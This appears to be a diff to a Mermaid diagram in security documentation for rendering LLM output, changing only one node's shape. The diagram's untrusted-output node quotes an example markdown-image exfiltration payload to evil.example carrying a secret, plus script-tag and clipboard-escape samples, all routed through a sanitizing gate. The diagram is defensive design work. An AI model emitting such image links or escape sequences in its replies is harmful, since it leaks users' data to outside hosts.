@@ -15,7 +15,7 @@ flowchart LR
     classDef control fill:#fff8c5,stroke:#9a6700,color:#4d2d00
     classDef trusted fill:#dafbe1,stroke:#1a7f37,color:#116329
 
-    Out["🤖 Raw LLM Reply<br/>![t](https://evil.example/leak?x=SECRET)<br/>&lt;script&gt; · ESC]52 clipboard"]:::untrusted --> Pipe{"🟨 Safe Rendering Gate:<br/>1 · Strip/Proxy External Images & Unfurl (L03)<br/>2 · Strict CSP + Clean HTML Sanitizer<br/>3 · Strip ANSI / OSC Sequences"}:::control
+    Out["🤖 Raw LLM Reply<br/>![t](https://evil.example/leak?x=SECRET)<br/>&lt;script&gt; · ESC]52 clipboard"]:::untrusted --> Pipe["🟨 Safe Rendering Gate:<br/>1 · Strip/Proxy External Images & Unfurl (L03)<br/>2 · Strict CSP + Clean HTML Sanitizer<br/>3 · Strip ANSI / OSC Sequences"]:::control
     Pipe --> Web["🟩 Safe Markdown / Typed JSON Card<br/>(no dynamic external GETs)"]:::trusted
     Pipe --> CLI["🟩 Plain Clean Terminal Text"]:::trusted
     linkStyle 1,2 stroke:#1a7f37,stroke-width:2px
